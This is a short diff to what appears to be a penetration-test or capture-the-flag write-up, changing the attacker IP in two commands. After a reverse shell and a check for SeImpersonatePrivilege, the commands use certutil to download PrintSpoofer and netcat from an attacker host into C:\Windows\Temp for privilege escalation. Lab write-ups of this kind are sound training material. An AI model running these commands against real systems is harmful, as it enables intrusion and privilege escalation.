@@ -18,7 +18,7 @@ I then used the `revshell.ps1` file to begin my reverse shell, as was done in th
 
 I am able to see that SeImpersonatePrivilege is enabled through my current privileges. From my attacker system, I ran the following commands:
 
-`certutil -urlcache -split -f "http://192.168.56.50/PrintSpoofer64.exe" C:\Windows\Temp\PrintSpoofer.exe`
+`certutil -urlcache -split -f "http://10.2.10.116/PrintSpoofer64.exe" C:\Windows\Temp\PrintSpoofer.exe`
 
-`certutil -urlcache -split -f "http://192.168.56.50/nc64.exe" C:\Windows\Temp\nc.exe`
+`certutil -urlcache -split -f "http://10.2.10.116/nc64.exe" C:\Windows\Temp\nc.exe`
 
